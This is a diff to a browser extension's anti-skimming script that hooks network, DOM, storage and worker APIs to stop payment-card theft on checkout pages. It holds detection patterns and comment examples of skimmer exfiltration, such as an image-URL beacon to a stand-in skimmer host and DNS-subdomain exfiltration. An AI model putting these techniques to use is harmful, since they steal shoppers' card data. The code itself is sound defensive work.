@@ -40,6 +40,24 @@
   const nativeXhrSend = XMLHttpRequest.prototype.send;
   const nativeWsSend = typeof WebSocket !== "undefined" ? WebSocket.prototype.send : null;
   const NativeEventSource = typeof EventSource !== "undefined" ? EventSource : null;
+  const NativeWebTransport = typeof WebTransport !== "undefined" ? WebTransport : null;
+  const NativeWorker = typeof Worker !== "undefined" ? Worker : null;
+  const NativeSharedWorker = typeof SharedWorker !== "undefined" ? SharedWorker : null;
+  const nativeWorkerPostMessage =
+    typeof Worker !== "undefined" && Worker.prototype?.postMessage
+      ? Worker.prototype.postMessage
+      : null;
+  const NativeFontFace = typeof FontFace !== "undefined" ? FontFace : null;
+  const NativeFormData = typeof FormData !== "undefined" ? FormData : null;
+  const nativeSetAttribute = Element.prototype.setAttribute;
+  const nativeStorageSetItem =
+    typeof Storage !== "undefined" && Storage.prototype?.setItem
+      ? Storage.prototype.setItem
+      : null;
+  const nativeSwRegister =
+    navigator?.serviceWorker && typeof navigator.serviceWorker.register === "function"
+      ? navigator.serviceWorker.register.bind(navigator.serviceWorker)
+      : null;
   const NativeRTCPeerConnection =
     typeof RTCPeerConnection !== "undefined"
       ? RTCPeerConnection
@@ -53,6 +71,10 @@
       ? globalThis.crypto.subtle.encrypt.bind(globalThis.crypto.subtle)
       : null;
   const nativeFormSubmit = HTMLFormElement.prototype.submit;
+  const nativeFormRequestSubmit =
+    typeof HTMLFormElement.prototype.requestSubmit === "function"
+      ? HTMLFormElement.prototype.requestSubmit
+      : null;
   const nativeWriteText =
     navigator?.clipboard?.writeText ? navigator.clipboard.writeText.bind(navigator.clipboard) : null;
   const nativeWrite =
@@ -301,21 +323,93 @@
     }
   }
 
-  // Curated synchronous payment-processor allowlist (mirrors crates/hearth-intel/src/reputation.rs).
+  // Curated synchronous payment-processor, e-commerce platform, & 3DS2 allowlist
+  // (mirrors crates/hearth-intel/src/reputation.rs so Stripe, Shopify, Etsy, Adyen, PayPal, etc. never break).
   const PAYMENT_PROCESSORS = new Set([
-    "stripe.com", "stripe.network", "adyen.com", "adyenpayments.com",
-    "braintreegateway.com", "braintree-api.com", "paypal.com", "paypalobjects.com",
-    "venmo.com", "squareup.com", "squarecdn.com", "klarna.com", "klarnacdn.net",
-    "shopify.com", "shopifycs.com", "shop.app", "checkout.com", "worldpay.com",
-    "authorize.net", "cybersource.com", "apple.com", "google.com", "affirm.com",
-    "afterpay.com", "clearpay.co.uk", "sezzle.com", "zip.co", "razorpay.com",
-    "mollie.com", "recurly.com", "chargebee.com", "bolt.com", "paddle.com",
-    "fastspring.com", "globalpayments.com", "elavon.com", "fiserv.com",
-    "cardconnect.com", "moneris.com", "bambora.com", "nuvei.com", "payu.com",
-    "mercadopago.com", "trustly.com", "gocardless.com", "cardinalcommerce.com",
-    "accertify.net", "forter.com", "signifyd.com", "riskified.com",
-    "amazon.com", "amazonpay.com",
+    "stripe.com", "stripe.network", "stripecdn.com",
+    "adyen.com", "adyenpayments.com",
+    "braintreegateway.com", "braintree-api.com",
+    "paypal.com", "paypalobjects.com", "venmo.com",
+    "squareup.com", "squarecdn.com",
+    "klarna.com", "klarnacdn.net",
+    "checkout.com", "worldpay.com", "authorize.net", "cybersource.com",
+    "apple.com", "google.com", "gstatic.com",
+    "affirm.com", "afterpay.com", "clearpay.co.uk", "sezzle.com", "zip.co",
+    "razorpay.com", "mollie.com", "recurly.com", "chargebee.com", "bolt.com",
+    "paddle.com", "fastspring.com", "globalpayments.com", "elavon.com",
+    "fiserv.com", "cardconnect.com", "moneris.com", "bambora.com", "nuvei.com",
+    "payu.com", "mercadopago.com", "trustly.com", "gocardless.com",
+    "amazon.com", "amazonpay.com", "payments-amazon.com",
+    "spreedly.com", "verygoodvault.com", "basistheory.com", "zuora.com",
+    "bluesnap.com", "paystack.com", "flutterwave.com", "wepay.com",
+    "2checkout.com", "verifone.com", "chasepaymentech.com", "firstdata.com",
+    "vantiv.com", "heartlandpaymentsystems.com", "nmi.com", "eway.com.au", "windcave.com",
+    // Major PCI e-commerce & hosted checkout platforms
+    "shopify.com", "shopifycs.com", "shopifycdn.com", "myshopify.com", "shop.app",
+    "etsy.com", "etsystatic.com",
+    "bigcommerce.com", "mybigcommerce.com",
+    "woocommerce.com", "wix.com", "wixstatic.com",
+    "squarespace.com", "sqspcdn.com", "ebay.com", "ebaystatic.com",
+    "gumroad.com", "lemonsqueezy.com",
+    // 3-D Secure (3DS2) & PCI fraud screening
+    "cardinalcommerce.com", "accertify.net", "forter.com", "signifyd.com",
+    "riskified.com", "sift.com", "siftscience.com", "kount.com", "kount.net",
+    "online-metrix.net", "arkoselabs.com", "arcot.com", "modirum.com", "netcetera.com",
   ]);
+
+  function isCurrentPageTrustedPaymentOrigin() {
+    try {
+      return PAYMENT_PROCESSORS.has(naiveRegistrable(location.hostname));
+    } catch {
+      return false;
+    }
+  }
+
+  // Fast synchronous high-entropy post-card ciphertext check so XHR, sendBeacon, WebSocket,
+  // storage, and Worker sinks catch encrypted skimmers (`CompatSkim`/`Payhijack`) synchronously.
+  function looksLikePostCardCiphertextSync(payloadText) {
+    if (!sensitiveFormMode || !payloadText) return false;
+    const now = Date.now();
+    if (now - lastCryptoAfterCardMs > 3000) return false;
+    const str = String(payloadText);
+    const matches = str.match(/[A-Za-z0-9+/_=-]{48,}/g);
+    if (!matches) return false;
+    for (const tok of matches) {
+      if (tok.startsWith("eyJ")) continue; // ordinary JWT header
+      const freq = new Map();
+      const sample = tok.slice(0, 256);
+      for (let i = 0; i < sample.length; i++) {
+        const ch = sample[i];
+        freq.set(ch, (freq.get(ch) || 0) + 1);
+      }
+      let ent = 0;
+      for (const c of freq.values()) {
+        const p = c / sample.length;
+        ent -= p * Math.log2(p);
+      }
+      if (ent >= 4.2) return true;
+    }
+    return false;
+  }
+
+  // Detect DNS-label subdomain exfiltration (`<24+ hex/base32 chars>.evil.example`) on checkouts.
+  function looksLikeDnsSubdomainExfil(destUrlStr) {
+    if (!sensitiveFormMode || !destUrlStr || isAllowedDestinationSync(destUrlStr)) return false;
+    try {
+      const host = new NativeURL(destUrlStr, location.href).hostname.toLowerCase();
+      const labels = host.split(".");
+      if (labels.length < 3) return false;
+      for (let i = 0; i < labels.length - 2; i++) {
+        const lbl = labels[i];
+        if (lbl.length >= 24 && (/^[0-9a-f]+$/.test(lbl) || /^[a-z2-7]+$/.test(lbl))) {
+          return true;
+        }
+      }
+    } catch {
+      // ignore
+    }
+    return false;
+  }
 
   function luhnValid(raw) {
     const digits = String(raw || "").replace(/\D/g, "");
@@ -530,9 +624,14 @@
   };
   XMLHttpRequest.prototype.send = function hearthXhrSend(body) {
     const urlStr = xhrMeta.get(this) || "";
-    if (sensitiveFormMode && activeCards.size > 0 && urlStr && !isAllowedDestinationSync(urlStr)) {
-      const combined = `${urlStr}\n${serializeBody(body)}`;
-      if (payloadLeaksCardSync(combined)) {
+    if (sensitiveFormMode && urlStr && !isAllowedDestinationSync(urlStr)) {
+      const bodyStr = serializeBody(body);
+      const combined = `${urlStr}\n${bodyStr}`;
+      if (isBlockchainRpcSync(urlStr, bodyStr)) {
+        reportBlockedSkimmer(urlStr, combined);
+        return;
+      }
+      if ((activeCards.size > 0 && payloadLeaksCardSync(combined)) || looksLikePostCardCiphertextSync(combined)) {
         reportBlockedSkimmer(urlStr, combined);
         return;
       }
@@ -540,28 +639,37 @@
     return nativeXhrSend.call(this, body);
   };
 
-  // 3. Wrap `navigator.sendBeacon`
+  // 3. Wrap `navigator.sendBeacon` (locked non-configurably where allowed)
   if (nativeSendBeacon) {
-    navigator.sendBeacon = function hearthSendBeacon(url, data) {
+    const wrappedBeacon = function hearthSendBeacon(url, data) {
       const urlStr = String(url || "");
-      if (sensitiveFormMode && activeCards.size > 0 && urlStr && !isAllowedDestinationSync(urlStr)) {
+      if (sensitiveFormMode && urlStr && !isAllowedDestinationSync(urlStr)) {
         const combined = `${urlStr}\n${serializeBody(data)}`;
-        if (payloadLeaksCardSync(combined)) {
+        if ((activeCards.size > 0 && payloadLeaksCardSync(combined)) || looksLikePostCardCiphertextSync(combined)) {
           reportBlockedSkimmer(urlStr, combined);
           return false;
         }
       }
       return nativeSendBeacon(url, data);
     };
+    try {
+      Object.defineProperty(navigator, "sendBeacon", {
+        value: wrappedBeacon,
+        configurable: false,
+        writable: false,
+      });
+    } catch {
+      navigator.sendBeacon = wrappedBeacon;
+    }
   }
 
   // 4. Wrap `WebSocket.prototype.send`
   if (nativeWsSend) {
     WebSocket.prototype.send = function hearthWsSend(data) {
       const urlStr = this?.url || "";
-      if (sensitiveFormMode && activeCards.size > 0 && urlStr && !isAllowedDestinationSync(urlStr)) {
+      if (sensitiveFormMode && urlStr && !isAllowedDestinationSync(urlStr)) {
         const combined = `${urlStr}\n${serializeBody(data)}`;
-        if (payloadLeaksCardSync(combined)) {
+        if ((activeCards.size > 0 && payloadLeaksCardSync(combined)) || looksLikePostCardCiphertextSync(combined)) {
           reportBlockedSkimmer(urlStr, combined);
           return;
         }
@@ -570,37 +678,199 @@
     };
   }
 
-  // 5. Wrap `HTMLFormElement.prototype.submit` (catches hidden injected form exfil)
+  // 5. Wrap `HTMLFormElement.prototype.submit` + `requestSubmit` (catches hidden injected form exfil)
+  function formLeaksCardToUntrusted(formEl) {
+    const action = formEl?.getAttribute?.("action") || location.href;
+    if (!sensitiveFormMode || activeCards.size === 0 || isAllowedDestinationSync(action)) {
+      return null;
+    }
+    const fd = NativeFormData ? serializeBody(new NativeFormData(formEl)) : "";
+    if (payloadLeaksCardSync(`${action}\n${fd}`)) {
+      return { action, fd };
+    }
+    return null;
+  }
   HTMLFormElement.prototype.submit = function hearthFormSubmit() {
-    const action = this.getAttribute("action") || location.href;
-    if (sensitiveFormMode && activeCards.size > 0 && !isAllowedDestinationSync(action)) {
-      const fd = serializeBody(new FormData(this));
-      if (payloadLeaksCardSync(`${action}\n${fd}`)) {
-        reportBlockedSkimmer(action, fd);
-        return;
-      }
+    const leak = formLeaksCardToUntrusted(this);
+    if (leak) {
+      reportBlockedSkimmer(leak.action, leak.fd);
+      return;
     }
     return nativeFormSubmit.call(this);
   };
+  if (nativeFormRequestSubmit) {
+    HTMLFormElement.prototype.requestSubmit = function hearthFormRequestSubmit(...args) {
+      const leak = formLeaksCardToUntrusted(this);
+      if (leak) {
+        reportBlockedSkimmer(leak.action, leak.fd);
+        return;
+      }
+      return nativeFormRequestSubmit.apply(this, args);
+    };
+  }
 
-  // 6. Wrap `Image.prototype.src` setter (catches `new Image().src = "https://skimmer/?c=..."`)
-  const imgSrcDesc = Object.getOwnPropertyDescriptor(HTMLImageElement.prototype, "src");
-  if (imgSrcDesc && imgSrcDesc.set) {
-    Object.defineProperty(HTMLImageElement.prototype, "src", {
-      configurable: true,
-      enumerable: imgSrcDesc.enumerable,
-      get: imgSrcDesc.get,
-      set(val) {
-        const urlStr = String(val || "");
-        if (sensitiveFormMode && activeCards.size > 0 && urlStr && !isAllowedDestinationSync(urlStr)) {
-          if (payloadLeaksCardSync(urlStr)) {
-            reportBlockedSkimmer(urlStr, urlStr);
-            return;
+  // 5b. Wrap `FormData` constructor to catch passive form harvesting by untrusted third-party scripts
+  if (NativeFormData) {
+    const WrappedFormData = function hearthFormData(form, submitter) {
+      if (sensitiveFormMode && activeCards.size > 0 && form && typeof form.querySelectorAll === "function") {
+        let touchesCard = false;
+        for (const inp of form.querySelectorAll("input")) {
+          if (ccInputs.has(inp)) {
+            touchesCard = true;
+            break;
           }
         }
-        return imgSrcDesc.set.call(this, val);
-      },
-    });
+        if (touchesCard) {
+          lastCardReadMs = Date.now();
+          const caller = extractExternalCallerFromStack(new Error().stack || "");
+          if (caller && !alertedCardReaders.has(caller)) {
+            alertedCardReaders.add(caller);
+            notifyBridge("card_reader_detected", {
+              pageUrl: location.href,
+              scriptUrl: caller,
+            });
+          }
+        }
+      }
+      return submitter !== undefined
+        ? new NativeFormData(form, submitter)
+        : form !== undefined
+        ? new NativeFormData(form)
+        : new NativeFormData();
+    };
+    WrappedFormData.prototype = NativeFormData.prototype;
+    try {
+      globalThis.FormData = WrappedFormData;
+    } catch {
+      // ignore if frozen
+    }
+  }
+
+  // 6. Wrap `Image.prototype.src`, `HTMLScriptElement.prototype.src`, `HTMLLinkElement.prototype.href`,
+  //    `Element.prototype.setAttribute`, and `FontFace` (blocks DOM-tag, DNS-prefetch, and CSS font exfil)
+  function checkDomUrlSink(rawUrl) {
+    const urlStr = String(rawUrl || "");
+    if (!sensitiveFormMode || !urlStr || isAllowedDestinationSync(urlStr)) return false;
+    if (activeCards.size > 0 && payloadLeaksCardSync(urlStr)) {
+      reportBlockedSkimmer(urlStr, urlStr);
+      return true;
+    }
+    if (looksLikeDnsSubdomainExfil(urlStr)) {
+      notifyBridge("dns_exfil_blocked", {
+        pageUrl: location.href,
+        destinationUrl: urlStr.slice(0, 240),
+      });
+      return true;
+    }
+    return false;
+  }
+
+  for (const [proto, prop] of [
+    [HTMLImageElement.prototype, "src"],
+    [HTMLScriptElement.prototype, "src"],
+    [HTMLLinkElement.prototype, "href"],
+  ]) {
+    const desc = Object.getOwnPropertyDescriptor(proto, prop);
+    if (desc && desc.set) {
+      try {
+        Object.defineProperty(proto, prop, {
+          configurable: true,
+          enumerable: desc.enumerable,
+          get: desc.get,
+          set(val) {
+            if (checkDomUrlSink(val)) return;
+            return desc.set.call(this, val);
+          },
+        });
+      } catch {
+        // ignore if non-configurable
+      }
+    }
+  }
+
+  Element.prototype.setAttribute = function hearthSetAttribute(name, value) {
+    if (sensitiveFormMode) {
+      const attr = String(name || "").toLowerCase();
+      if (attr === "src" || attr === "href" || attr === "action" || attr === "ping") {
+        if (checkDomUrlSink(value)) return;
+      }
+    }
+    return nativeSetAttribute.call(this, name, value);
+  };
+
+  if (NativeFontFace) {
+    const WrappedFontFace = function hearthFontFace(family, source, descriptors) {
+      if (sensitiveFormMode && typeof source === "string") {
+        const urls = source.match(/https?:\/\/[^)"'\s]+/gi) || [];
+        for (const u of urls) {
+          if (checkDomUrlSink(u)) {
+            throw new TypeError("Blocked font-based exfiltration on payment checkout by Hearth Browser Shield");
+          }
+        }
+      }
+      return new NativeFontFace(family, source, descriptors);
+    };
+    WrappedFontFace.prototype = NativeFontFace.prototype;
+    try {
+      globalThis.FontFace = WrappedFontFace;
+    } catch {
+      // ignore
+    }
+  }
+
+  // 6b. Defeat Stash-and-Exfil (`localStorage` / `sessionStorage` / `document.cookie`) on checkouts.
+  //     PCI-DSS prohibits storing payment card numbers in browser storage or cookies; never blocks
+  //     normal cart JSON, Stripe/Shopify/Etsy session tokens, or code running inside a trusted PCI origin.
+  if (nativeStorageSetItem && typeof Storage !== "undefined") {
+    Storage.prototype.setItem = function hearthStorageSetItem(key, value) {
+      if (sensitiveFormMode && !isCurrentPageTrustedPaymentOrigin()) {
+        const valStr = String(value ?? "");
+        const leaksCard = activeCards.size > 0 && payloadLeaksCardSync(valStr);
+        const postCardCipher =
+          looksLikePostCardCiphertextSync(valStr) &&
+          Boolean(extractExternalCallerFromStack(new Error().stack || ""));
+        if (leaksCard || postCardCipher) {
+          notifyBridge("storage_exfil_blocked", {
+            pageUrl: location.href,
+            sink: "web_storage",
+            key: String(key || "").slice(0, 64),
+          });
+          return;
+        }
+      }
+      return nativeStorageSetItem.call(this, key, value);
+    };
+  }
+
+  const cookieDesc = Object.getOwnPropertyDescriptor(Document.prototype, "cookie");
+  if (cookieDesc && cookieDesc.set && cookieDesc.get) {
+    try {
+      Object.defineProperty(Document.prototype, "cookie", {
+        configurable: true,
+        enumerable: cookieDesc.enumerable,
+        get: cookieDesc.get,
+        set(val) {
+          if (sensitiveFormMode && !isCurrentPageTrustedPaymentOrigin()) {
+            const valStr = String(val ?? "");
+            const leaksCard = activeCards.size > 0 && payloadLeaksCardSync(valStr);
+            const postCardCipher =
+              looksLikePostCardCiphertextSync(valStr) &&
+              Boolean(extractExternalCallerFromStack(new Error().stack || ""));
+            if (leaksCard || postCardCipher) {
+              notifyBridge("storage_exfil_blocked", {
+                pageUrl: location.href,
+                sink: "document_cookie",
+                key: valStr.split("=")[0].slice(0, 64),
+              });
+              return;
+            }
+          }
+          return cookieDesc.set.call(this, val);
+        },
+      });
+    } catch {
+      // ignore
+    }
   }
 
   // 7. Wrap `RTCPeerConnection` & `RTCDataChannel.prototype.send` (`KghRtc` / `QuickFetch` / `RTCGnaw` WebRTC skimmers!)
@@ -682,7 +952,171 @@
       return new NativeEventSource(url, opts);
     };
     WrappedES.prototype = NativeEventSource.prototype;
-    globalThis.EventSource = WrappedES;
+    try {
+      Object.defineProperty(globalThis, "EventSource", {
+        value: WrappedES,
+        configurable: false,
+        writable: false,
+      });
+    } catch {
+      globalThis.EventSource = WrappedES;
+    }
+  }
+
+  // 9. Block `WebTransport` (HTTP/3 QUIC) to unallowlisted third-party hosts on active checkouts
+  if (NativeWebTransport) {
+    const WrappedWT = function hearthWebTransport(url, opts) {
+      const urlStr = String(url || "");
+      if (sensitiveFormMode && urlStr && !isAllowedDestinationSync(urlStr)) {
+        notifyBridge("webtransport_blocked", {
+          pageUrl: location.href,
+          destinationUrl: urlStr.slice(0, 240),
+        });
+        throw new DOMException(
+          "WebTransport blocked on payment checkout by Hearth Browser Shield",
+          "SecurityError"
+        );
+      }
+      return new NativeWebTransport(url, opts);
+    };
+    WrappedWT.prototype = NativeWebTransport.prototype;
+    try {
+      Object.defineProperty(globalThis, "WebTransport", {
+        value: WrappedWT,
+        configurable: false,
+        writable: false,
+      });
+    } catch {
+      globalThis.WebTransport = WrappedWT;
+    }
+  }
+
+  // 10. Guard `Worker` / `SharedWorker` & `Worker.prototype.postMessage` (compatible with 3DS & benign blob workers:
+  //     blocks untrusted cross-origin workers during checkout AND blocks card/ciphertext exfil via postMessage!)
+  function checkWorkerMessage(msg) {
+    if (!sensitiveFormMode || isCurrentPageTrustedPaymentOrigin()) return false;
+    let serialized = "";
+    try {
+      serialized = typeof msg === "string" ? msg : JSON.stringify(msg);
+    } catch {
+      serialized = serializeBody(msg);
+    }
+    if ((activeCards.size > 0 && payloadLeaksCardSync(serialized)) || looksLikePostCardCiphertextSync(serialized)) {
+      notifyBridge("worker_exfil_blocked", {
+        pageUrl: location.href,
+        payloadLen: serialized.length,
+      });
+      return true;
+    }
+    return false;
+  }
+
+  if (NativeWorker) {
+    const WrappedWorker = function hearthWorker(scriptURL, options) {
+      const urlStr = String(scriptURL || "");
+      if (
+        sensitiveFormMode &&
+        /^https?:/i.test(urlStr) &&
+        !isAllowedDestinationSync(urlStr)
+      ) {
+        notifyBridge("worker_exfil_blocked", {
+          pageUrl: location.href,
+          destinationUrl: urlStr.slice(0, 240),
+        });
+        throw new DOMException(
+          "Untrusted cross-origin Worker blocked on payment checkout by Hearth Browser Shield",
+          "SecurityError"
+        );
+      }
+      return options !== undefined
+        ? new NativeWorker(scriptURL, options)
+        : new NativeWorker(scriptURL);
+    };
+    WrappedWorker.prototype = NativeWorker.prototype;
+    try {
+      Object.defineProperty(globalThis, "Worker", {
+        value: WrappedWorker,
+        configurable: false,
+        writable: false,
+      });
+    } catch {
+      globalThis.Worker = WrappedWorker;
+    }
+  }
+
+  if (NativeSharedWorker) {
+    const WrappedSW = function hearthSharedWorker(scriptURL, options) {
+      const urlStr = String(scriptURL || "");
+      if (
+        sensitiveFormMode &&
+        /^https?:/i.test(urlStr) &&
+        !isAllowedDestinationSync(urlStr)
+      ) {
+        notifyBridge("worker_exfil_blocked", {
+          pageUrl: location.href,
+          destinationUrl: urlStr.slice(0, 240),
+        });
+        throw new DOMException(
+          "Untrusted SharedWorker blocked on payment checkout by Hearth Browser Shield",
+          "SecurityError"
+        );
+      }
+      return options !== undefined
+        ? new NativeSharedWorker(scriptURL, options)
+        : new NativeSharedWorker(scriptURL);
+    };
+    WrappedSW.prototype = NativeSharedWorker.prototype;
+    try {
+      Object.defineProperty(globalThis, "SharedWorker", {
+        value: WrappedSW,
+        configurable: false,
+        writable: false,
+      });
+    } catch {
+      globalThis.SharedWorker = WrappedSW;
+    }
+  }
+
+  if (nativeWorkerPostMessage && typeof Worker !== "undefined") {
+    Worker.prototype.postMessage = function hearthWorkerPostMessage(message, ...rest) {
+      if (checkWorkerMessage(message)) {
+        return;
+      }
+      return nativeWorkerPostMessage.call(this, message, ...rest);
+    };
+  }
+
+  // 11. Guard `navigator.serviceWorker.register` against third-party persistent skimmer installation
+  //     (allows legitimate first-party Shopify/Etsy/PWA service workers!)
+  if (nativeSwRegister && navigator?.serviceWorker) {
+    const wrappedSwReg = function hearthSwRegister(scriptURL, options) {
+      if (sensitiveFormMode && !isCurrentPageTrustedPaymentOrigin()) {
+        const caller = extractExternalCallerFromStack(new Error().stack || "");
+        if (caller) {
+          notifyBridge("service_worker_blocked", {
+            pageUrl: location.href,
+            scriptUrl: String(scriptURL || "").slice(0, 200),
+            caller: caller.slice(0, 200),
+          });
+          return NativePromise.reject(
+            new DOMException(
+              "Third-party Service Worker registration blocked during checkout by Hearth Browser Shield",
+              "SecurityError"
+            )
+          );
+        }
+      }
+      return nativeSwRegister(scriptURL, options);
+    };
+    try {
+      Object.defineProperty(navigator.serviceWorker, "register", {
+        value: wrappedSwReg,
+        configurable: false,
+        writable: false,
+      });
+    } catch {
+      // ignore if frozen
+    }
   }
 
   // =========================================================================
@@ -697,7 +1131,7 @@
     const text = (document.body?.innerText || "").slice(0, 12000).toLowerCase();
     if (!text) return false;
     const hasBrand =
-      /(windows defender|microsoft defender|microsoft support|apple security|apple support|windows security alert|mcafee security alert|norton security alert|geek squad)/.test(
+      /(windows defender|microsoft defender|microsoft support|apple security|apple support|windows security alert|mcafee security alert|norton security alert|geek squad|tirion hearth|hearth security|hearth support|tirion support)/.test(
         text
       );
     const hasPanic =
